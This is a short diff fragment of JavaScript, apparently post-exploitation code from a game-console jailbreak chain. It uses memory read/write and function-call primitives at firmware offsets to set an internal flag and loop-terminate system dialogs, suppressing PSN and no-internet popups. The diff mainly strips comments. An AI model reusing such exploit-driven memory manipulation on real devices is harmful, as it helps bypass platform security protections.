             const is_running_addr = on_error_retry_timer_addr + 0x60n;
-            //await log("is_running_addr: " + toHex(is_running_addr));
             
-            // Set is_running to 1 (true)
             write8(is_running_addr, 0x1n);
             
             await log("PSN popup disabled!");
             
         } else {
             
-            // This is voodoo hack
             await log("Disabling PSN and no internet popup...");
             
             const sceMsgDialogTerminate   = read64(Y2_OFFSET.sceMsgDialogTerminate);
             const sceErrorDialogTerminate = read64(Y2_OFFSET.sceErrorDialogTerminate);
             
             const timespec = malloc(0x10);
-            write64(timespec,      0n);       // tv_sec  = 0
-            write64(timespec + 8n, 1000000n); // tv_nsec = 1ms
+            write64(timespec,      0n);
+            write64(timespec + 8n, 1000000n);
                         
             while (call(sceMsgDialogTerminate) !== 0n) {
                 call(sceErrorDialogTerminate);
